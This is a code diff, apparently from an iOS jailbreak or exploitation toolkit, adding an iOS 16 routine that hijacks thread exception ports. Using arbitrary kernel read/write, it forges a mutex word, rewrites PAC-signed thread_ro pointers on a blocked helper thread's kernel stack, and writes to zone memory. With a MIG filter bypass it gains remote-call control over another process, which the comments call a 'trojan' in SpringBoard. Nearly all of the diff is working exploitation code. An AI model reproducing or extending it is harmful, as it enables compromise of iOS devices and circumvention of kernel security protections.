@@ -548,6 +548,310 @@ static void reap_dead_port_names_if_needed(const char *reason)
     (void)reap_dead_port_names(reason);
 }
 
+// ------------------------------------------------------------------
+// iOS 16 exception-port install (KeepSword lara setExceptionPortOnThreadIOS16,
+// device-proven on iPhone 12 / 16.6). Ported fix15.
+//
+// Mechanism: a suspended helper pthread whose entry point is
+// thread_set_exception_ports(dummyMach, ...). Before resume, the dummy
+// thread's mutex word is forced to the interlock-only state, so when the
+// helper runs and the kernel tries to lock the dummy thread's mutex inside
+// thread_set_exception_ports, the helper blocks IN KERNEL with its stack
+// holding a reference to the dummy thread's TRO. We then rewrite every
+// dummy-TRO reference on the helper's kernel stack (plus the saved x27) to
+// the TARGET thread's TRO — so when the mutex releases, the exception actions
+// land on the target thread instead of the dummy.
+//
+// arm64e note: TRO references on the kernel stack are PAC-signed, so all
+// matching is done through __xpaci comparison, never raw memmem.
+// ------------------------------------------------------------------
+#define RC16_OFF_THREAD_RO_EXC_ACTIONS   0x58
+#define RC16_KERNEL_SAVED_X27            0x40
+#define RC16_EXC_GUARD_INDEX             12
+#define RC16_EXCEPTION_ACTION_SIZE       0x20
+#define RC16_EXCEPTION_ACTION_PORT       0x0
+#define RC16_EXCEPTION_ACTION_FLAVOR     0x8
+#define RC16_EXCEPTION_ACTION_BEHAVIOR   0xc
+#define RC16_LCK_MTX_INTERLOCK_ONLY      0x10000000
+#define RC16_ZONE_WRITE_LEN              0x20
+
+static struct {
+    uint64_t threadRo;
+    uint64_t actions;
+} g_rc16_exception_actions_restore[8];
+static int g_rc16_exception_actions_restore_count = 0;
+
+static bool rc16_ptr_matches(uint64_t lhs, uint64_t rhs) {
+    if (lhs == rhs) return true;
+    if (!lhs || !rhs) return false;
+    return __xpaci(lhs) == __xpaci(rhs);
+}
+
+static bool rc16_find_ptr_match(const void *buffer, size_t size, uint64_t needle,
+                                size_t *offsetOut, uint64_t *valueOut) {
+    const uint8_t *bytes = (const uint8_t *)buffer;
+    for (size_t off = 0; off + sizeof(uint64_t) <= size; off += sizeof(uint64_t)) {
+        uint64_t value = 0;
+        memcpy(&value, bytes + off, sizeof(value));
+        if (rc16_ptr_matches(value, needle)) {
+            if (offsetOut) *offsetOut = off;
+            if (valueOut) *valueOut = value;
+            return true;
+        }
+    }
+    return false;
+}
+
+static int rc16_replace_ptr_matches(uint64_t base, size_t size,
+                                    uint64_t needle, uint64_t replacement) {
+    uint8_t *buffer = malloc(size);
+    if (!buffer) return 0;
+    memset(buffer, 0, size);
+    kreadbuf(base, buffer, size);
+
+    int count = 0;
+    for (size_t off = 0; off + sizeof(uint64_t) <= size; off += sizeof(uint64_t)) {
+        uint64_t value = 0;
+        memcpy(&value, buffer + off, sizeof(value));
+        if (!rc16_ptr_matches(value, needle)) continue;
+        kwrite64(base + off, replacement);
+        if (rc16_ptr_matches(kread64(base + off), replacement)) count++;
+    }
+    free(buffer);
+    return count;
+}
+
+static bool rc16_write64_in_zone_block(uint64_t addr, uint64_t value) {
+    uint64_t base = addr & ~((uint64_t)RC16_ZONE_WRITE_LEN - 1);
+    uint8_t block[RC16_ZONE_WRITE_LEN] = {0};
+    kreadbuf(base, block, sizeof(block));
+    size_t off = (size_t)(addr - base);
+    if (off + sizeof(value) > sizeof(block)) return false;
+    memcpy(block + off, &value, sizeof(value));
+    kwrite_zone_element(base, block, sizeof(block));
+    return kread64(addr) == value;
+}
+
+static void rc16_remember_exception_actions(uint64_t threadRo, uint64_t actions) {
+    if (!threadRo) return;
+    for (int i = 0; i < g_rc16_exception_actions_restore_count; i++) {
+        if (g_rc16_exception_actions_restore[i].threadRo == threadRo) return;
+    }
+    if (g_rc16_exception_actions_restore_count >= (int)(sizeof(g_rc16_exception_actions_restore) / sizeof(g_rc16_exception_actions_restore[0])))
+        return;
+    g_rc16_exception_actions_restore[g_rc16_exception_actions_restore_count].threadRo = threadRo;
+    g_rc16_exception_actions_restore[g_rc16_exception_actions_restore_count].actions = actions;
+    g_rc16_exception_actions_restore_count++;
+}
+
+void rc16_restore_exception_actions(void) {
+    for (int i = 0; i < g_rc16_exception_actions_restore_count; i++) {
+        uint64_t tro = g_rc16_exception_actions_restore[i].threadRo;
+        uint64_t actions = g_rc16_exception_actions_restore[i].actions;
+        rc16_write64_in_zone_block(tro + RC16_OFF_THREAD_RO_EXC_ACTIONS, actions);
+        printf("[rc16] restore exc-actions tro=%#llx actions=%#llx\n", tro, actions);
+    }
+    g_rc16_exception_actions_restore_count = 0;
+}
+
+static bool rc16_verify_exception_actions(uint64_t thread, mach_port_t exceptionPort, const char *stage) {
+    uint64_t tro = thread_get_t_tro(thread);
+    uint64_t actions = tro ? kread64(tro + RC16_OFF_THREAD_RO_EXC_ACTIONS) : 0;
+    uint64_t guardAction = actions + (RC16_EXC_GUARD_INDEX * RC16_EXCEPTION_ACTION_SIZE);
+    uint64_t expectedPort = task_get_ipc_port_kobject(task_self(), exceptionPort);
+    uint64_t port = actions ? kread64(guardAction + RC16_EXCEPTION_ACTION_PORT) : 0;
+    uint32_t behavior = actions ? kread32(guardAction + RC16_EXCEPTION_ACTION_BEHAVIOR) : 0;
+    uint32_t flavor = actions ? kread32(guardAction + RC16_EXCEPTION_ACTION_FLAVOR) : 0;
+    bool ok = actions &&
+              rc16_ptr_matches(port, expectedPort) &&
+              behavior == (EXCEPTION_STATE | MACH_EXCEPTION_CODES) &&
+              flavor == ARM_THREAD_STATE64;
+    printf("[rc16] verify exc-actions %s: thread=%#llx tro=%#llx actions=%#llx port=%#llx expected=%#llx behavior=%#x flavor=%#x ok=%d\n",
+           stage, thread, tro, actions, port, expectedPort, behavior, flavor, ok);
+    return ok;
+}
+
+static bool rc16_install_shared_dummy_exception_actions(uint64_t thread, mach_port_t exceptionPort,
+                                                        mach_port_t dummyThreadMach, uint64_t dummyTro,
+                                                        uint32_t exceptionMask) {
+    kern_return_t kr = thread_set_exception_ports(dummyThreadMach, exceptionMask, exceptionPort,
+                                                  EXCEPTION_STATE | MACH_EXCEPTION_CODES,
+                                                  ARM_THREAD_STATE64);
+    uint64_t targetTro = thread_get_t_tro(thread);
+    uint64_t targetOldActions = targetTro ? kread64(targetTro + RC16_OFF_THREAD_RO_EXC_ACTIONS) : 0;
+    uint64_t dummyActions = dummyTro ? kread64(dummyTro + RC16_OFF_THREAD_RO_EXC_ACTIONS) : 0;
+    printf("[rc16] shared-actions fallback: kr=%#x thread=%#llx target_tro=%#llx dummy_tro=%#llx dummy_actions=%#llx\n",
+           kr, thread, targetTro, dummyTro, dummyActions);
+    if (!targetTro || !is_kaddr_valid(targetTro)) return false;
+    if (!dummyActions || !is_kaddr_valid(dummyActions)) return false;
+
+    rc16_remember_exception_actions(targetTro, targetOldActions);
+    uint64_t writeAddr = targetTro + RC16_OFF_THREAD_RO_EXC_ACTIONS;
+    bool wrote = rc16_write64_in_zone_block(writeAddr, dummyActions);
+    return wrote && rc16_ptr_matches(kread64(writeAddr), dummyActions);
+}
+
+bool set_exception_port_on_thread_ios16(mach_port_t exceptionPort, uint64_t currThread, bool useMigFilterBypass) {
+    bool success = false;
+
+    void *thread_set_exception_ports_addr = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
+    void *pthread_exit_addr = dlsym(RTLD_DEFAULT, "pthread_exit");
+    if (!thread_set_exception_ports_addr || !pthread_exit_addr) return false;
+    if (!g_RC_dummyThreadMach || !is_kaddr_valid(g_RC_dummyThreadAddr) ||
+        !is_kaddr_valid(g_RC_dummyThreadTro) || !is_kaddr_valid(currThread)) {
+        printf("[rc16] prerequisites missing dummy mach=%#x addr=%#llx tro=%#llx target=%#llx\n",
+               g_RC_dummyThreadMach, g_RC_dummyThreadAddr, g_RC_dummyThreadTro, currThread);
+        return false;
+    }
+
+    pthread_t pthread = NULL;
+    int pthreadErr = pthread_create_suspended_np(&pthread, NULL,
+        (void *(*)(void *))thread_set_exception_ports_addr, NULL);
+    if (pthreadErr != 0 || !pthread) return false;
+
+    mach_port_t machThread = pthread_mach_thread_np(pthread);
+    if (machThread == MACH_PORT_NULL) {
+        pthread_cancel(pthread);
+        return false;
+    }
+    uint64_t machThreadAddr = task_get_ipc_port_kobject(task_self(), machThread);
+    if (!machThreadAddr || !is_kaddr_valid(machThreadAddr)) {
+        pthread_cancel(pthread);
+        return false;
+    }
+
+    if (useMigFilterBypass)
+        mig_bypass_monitor_threads(g_RC_selfThreadAddr, machThreadAddr);
+
+    arm_thread_state64_internal state;
+    memset(&state, 0, sizeof(state));
+    mach_msg_type_number_t count = ARM_THREAD_STATE64_COUNT;
+    kern_return_t kr = thread_get_state(machThread, ARM_THREAD_STATE64, (thread_state_t)&state, &count);
+    if (kr != KERN_SUCCESS) {
+        pthread_cancel(pthread);
+        return false;
+    }
+
+    arm_thread_state64_set_pc_fptr(state, thread_set_exception_ports_addr);
+    arm_thread_state64_set_lr_fptr(state, pthread_exit_addr);
+
+    uint64_t exceptionMask = EXC_MASK_GUARD |
+                             EXC_MASK_BAD_ACCESS |
+                             EXC_MASK_BAD_INSTRUCTION |
+                             EXC_MASK_BREAKPOINT |
+                             EXC_MASK_ARITHMETIC;
+
+    state.__x[0] = g_RC_dummyThreadMach;
+    state.__x[1] = exceptionMask;
+    state.__x[2] = exceptionPort;
+    state.__x[3] = EXCEPTION_STATE | MACH_EXCEPTION_CODES;
+    state.__x[4] = ARM_THREAD_STATE64;
+
+    if (useMigFilterBypass) usleep(100000);
+
+    if (!thread_set_state_wrapper(machThread, machThreadAddr, &state)) {
+        pthread_cancel(pthread);
+        return false;
+    }
+    if (useMigFilterBypass) usleep(100000);
+
+    // Force the dummy thread's mutex into interlock-only state so the helper
+    // blocks inside thread_set_exception_ports and keeps a live kernel stack.
+    uint32_t dummyOriginalMutex = kread32(g_RC_dummyThreadAddr + off_thread_mutex_lck_mtx_data);
+    kwrite32(g_RC_dummyThreadAddr + off_thread_mutex_lck_mtx_data, RC16_LCK_MTX_INTERLOCK_ONLY);
+    printf("[rc16] helper staged target=%#llx dummy mutex fake=%#x original=%#x\n",
+           currThread, kread32(g_RC_dummyThreadAddr + off_thread_mutex_lck_mtx_data), dummyOriginalMutex);
+
+    if (!thread_resume_wrapper(machThread)) {
+        kwrite32(g_RC_dummyThreadAddr + off_thread_mutex_lck_mtx_data, dummyOriginalMutex);
+        pthread_cancel(pthread);
+        return false;
+    }
+
+    uint64_t targetTro = thread_get_t_tro(currThread);
+    uint64_t targetActionsBefore = targetTro ? kread64(targetTro + RC16_OFF_THREAD_RO_EXC_ACTIONS) : 0;
+    if (targetTro) rc16_remember_exception_actions(targetTro, targetActionsBefore);
+
+    for (int i = 0; i < 10; i++) {
+        usleep(200000);
+
+        uint64_t kstack = thread_get_kstackptr(machThreadAddr);
+        if (!kstack) {
+            printf("[rc16] iter %d kstack=0 retry\n", i);
+            continue;
+        }
+
+        uint64_t kernelSP = kread64(kstack + off_arm_kernel_saved_state_sp);
+        if (!kernelSP || !is_kaddr_valid(kernelSP)) {
+            printf("[rc16] iter %d SP=0 retry\n", i);
+            continue;
+        }
+
+        uint64_t searchBase = trunc_page(kernelSP);
+        size_t searchSize = 0x4000;
+        uint8_t *dataBuff = malloc(searchSize);
+        if (!dataBuff) break;
+        memset(dataBuff, 0, searchSize);
+        kreadbuf(searchBase, dataBuff, searchSize);
+
+        size_t foundOffset = 0;
+        uint64_t foundValue = 0;
+        bool found = rc16_find_ptr_match(dataBuff, searchSize, g_RC_dummyThreadTro, &foundOffset, &foundValue);
+        free(dataBuff);
+        if (!found) {
+            printf("[rc16] iter %d dummy tro=%#llx not found at %#llx\n", i, g_RC_dummyThreadTro, searchBase);
+            continue;
+        }
+
+        int replaceCount = rc16_replace_ptr_matches(searchBase, searchSize, g_RC_dummyThreadTro, targetTro);
+        printf("[rc16] iter %d stack tro replace count=%d base=%#llx\n", i, replaceCount, searchBase);
+        if (replaceCount <= 0) continue;
+
+        uint64_t savedX27Addr = kstack + RC16_KERNEL_SAVED_X27;
+        uint64_t savedX27Before = kread64(savedX27Addr);
+        if (rc16_ptr_matches(savedX27Before, g_RC_dummyThreadTro)) {
+            kwrite64(savedX27Addr, targetTro);
+            printf("[rc16] iter %d saved-x27 swapped %#llx -> %#llx\n", i, savedX27Before, targetTro);
+        }
+
+        // Unblock the helper so it completes thread_set_exception_ports with
+        // the swapped TRO, then restore the dummy mutex word.
+        kwrite32(g_RC_dummyThreadAddr + off_thread_mutex_lck_mtx_data, dummyOriginalMutex);
+        usleep(100000);
+
+        if (rc16_verify_exception_actions(currThread, exceptionPort, "after-stack-swap")) {
+            success = true;
+            break;
+        }
+
+        printf("[rc16] stack tro swap did not install actions, trying shared dummy actions\n");
+        if (rc16_install_shared_dummy_exception_actions(currThread, exceptionPort,
+                                                        g_RC_dummyThreadMach, g_RC_dummyThreadTro,
+                                                        (uint32_t)exceptionMask) &&
+            rc16_verify_exception_actions(currThread, exceptionPort, "after-shared-actions")) {
+            success = true;
+            break;
+        }
+        kwrite32(g_RC_dummyThreadAddr + off_thread_mutex_lck_mtx_data, RC16_LCK_MTX_INTERLOCK_ONLY);
+    }
+
+    // Give the helper a moment to drain out of the kernel once the mutex word
+    // is back to normal; never cancel a helper that is still in-kernel.
+    uint64_t helperKstack = 0;
+    for (int spin = 0; spin < 5000; spin++) {
+        helperKstack = thread_get_kstackptr(machThreadAddr);
+        if (!helperKstack) break;
+        usleep(1000);
+    }
+    printf("[rc16] helper cleanup kstack=%#llx success=%d\n", helperKstack, success);
+
+    thread_set_exception_ports(g_RC_dummyThreadMach, 0, exceptionPort,
+                               EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
+
+    if (useMigFilterBypass) usleep(100000);
+    return success;
+}
+
 bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread, bool useMigFilterBypass) {
     bool success = false;
 
@@ -993,6 +1297,7 @@ void abandon_remote_call_internal(void) {
     // Skip every SB-side IPC. Caller has decided that the remote task is dead
     // (typically SpringBoard finished a respawn). Touching the dead trojan
     // would hang for the call timeout. Local resources still need releasing.
+    if (gCofiIOSBelow17) rc16_restore_exception_actions();
     destroy_exception_port(g_RC_firstExceptionPort);
     destroy_exception_port(g_RC_secondExceptionPort);
     if (g_RC_dummyThread) pthread_cancel(g_RC_dummyThread);
@@ -1526,6 +1831,8 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     int retryCount = 0;
     int validThreadCount = 0;
     int successThreadCount = 0;
+    int triedThreadCount = 0;
+#define RC_THREAD_WALK_MAX_TRIES 32
     // xnu-8796 (iOS 16.x): the task-side threads queue HEAD sits at task+0x58
     // (KeepSword lara rc_ios16_task_threads_head_offset, 16-proven); the
     // off_task_threads_next value on 16.x is the THREAD-side queue link (0x350).
@@ -1561,7 +1868,10 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         }
 
         if (task == g_RC_taskAddr) {
-            if (!set_exception_port_on_thread(g_RC_firstExceptionPort, currThread, useMigFilterBypass)) {
+            bool portInstalled = gCofiIOSBelow17
+                ? set_exception_port_on_thread_ios16(g_RC_firstExceptionPort, currThread, useMigFilterBypass)
+                : set_exception_port_on_thread(g_RC_firstExceptionPort, currThread, useMigFilterBypass);
+            if (!portInstalled) {
                 printf("[%s:%d] Set exception port on thread:0x%llx failed\n", __FUNCTION__, __LINE__, (unsigned long long)currThread);
                 if (!validThreadCount) {
                     printf("[%s:%d] failed on first thread, resetting first thread and currThread\n", __FUNCTION__, __LINE__);
@@ -1574,8 +1884,22 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                 // Inject a EXC_GUARD exception on this thread
                 if (!inject_guard_exception(currThread, guardCode)) {
                     printf("[%s:%d] Inject EXC_GUARD on thread:0x%llx failed, not injecting\n", __FUNCTION__, __LINE__, (unsigned long long)currThread);
+                    triedThreadCount++;
+                    if (triedThreadCount >= RC_THREAD_WALK_MAX_TRIES) {
+                        printf("[%s:%d] tried %d threads without a successful guard inject, aborting\n",
+                               __FUNCTION__, __LINE__, triedThreadCount);
+                        break;
+                    }
+                    uint64_t nextAfterInjectFail = kread64(currThread + off_thread_task_threads_next);
+                    if (nextAfterInjectFail && is_kaddr_valid(nextAfterInjectFail) &&
+                        !(gCofiIOSBelow17 && nextAfterInjectFail == g_RC_taskAddr + 0x58)) {
+                        printf("[%s:%d] advancing to next thread %#llx after guard-inject failure\n",
+                               __FUNCTION__, __LINE__, (unsigned long long)nextAfterInjectFail);
+                        currThread = nextAfterInjectFail;
+                        continue;
+                    }
                     if (!validThreadCount) {
-                        printf("[%s:%d] failed on first thread, resetting first thread and currThread\n", __FUNCTION__, __LINE__);
+                        printf("[%s:%d] failed on first thread and list unusable, resetting first thread and currThread\n", __FUNCTION__, __LINE__);
                         firstThread = retry_first_thread(useMigFilterBypass);
                         currThread = firstThread;
                         retryCount++;
@@ -1645,6 +1969,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     if(!wait_exception(firstExceptionPort, &exc, firstExceptionTimeoutMS, false)) {
         printf("[%s:%d] Failed to receive first exception within %dms\n",
                __FUNCTION__, __LINE__, firstExceptionTimeoutMS);
+        if (gCofiIOSBelow17) rc16_restore_exception_actions();
         for (NSNumber *thread in g_RC_threadList) {
             clear_guard_exception(thread.unsignedLongLongValue);
         }
